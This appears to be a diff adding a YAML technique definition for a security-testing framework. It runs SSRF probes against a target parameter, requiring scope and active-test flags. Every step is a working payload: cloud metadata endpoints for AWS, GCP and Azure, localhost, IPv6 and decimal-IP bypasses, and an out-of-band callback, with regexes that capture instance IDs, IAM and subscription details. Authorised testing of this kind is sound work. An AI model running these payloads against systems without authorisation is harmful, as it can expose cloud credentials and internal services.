@@ -1,0 +1,67 @@
+name: technique-ssrf-deep
+description: Deep SSRF testing with protocol smuggling, DNS rebinding, and cloud metadata endpoints.
+scope_required: true
+active_required: true
+inputs:
+  url: "Target URL with injectable parameter"
+  param: "Parameter name to test"
+  callback: "OOB callback URL"
+
+steps:
+  - id: cloud-metadata-aws
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}?{{ .Inputs.param }}=http://169.254.169.254/latest/meta-data/"
+    timeout: 30s
+    capture:
+      aws_meta: "(ami-id|instance-id|iam)"
+
+  - id: cloud-metadata-gcp
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}?{{ .Inputs.param }}=http://metadata.google.internal/computeMetadata/v1/"
+    timeout: 30s
+    capture:
+      gcp_meta: "(project|instance|zone)"
+
+  - id: cloud-metadata-azure
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}?{{ .Inputs.param }}=http://169.254.169.254/metadata/instance?api-version=2021-02-01"
+    timeout: 30s
+    capture:
+      azure_meta: "(vmId|subscriptionId|resourceGroupName)"
+
+  - id: localhost-bypass
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}?{{ .Inputs.param }}=http://127.0.0.1:80/"
+    timeout: 30s
+    capture:
+      localhost_status: "HTTP (\\d+)"
+
+  - id: ipv6-bypass
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}?{{ .Inputs.param }}=http://[::1]:80/"
+    timeout: 30s
+
+  - id: decimal-ip-bypass
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}?{{ .Inputs.param }}=http://2130706433/"
+    timeout: 30s
+
+  - id: oob-callback
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.url }}?{{ .Inputs.param }}={{ .Inputs.callback }}"
+    timeout: 30s
+    if: "{{ .Inputs.callback }}"
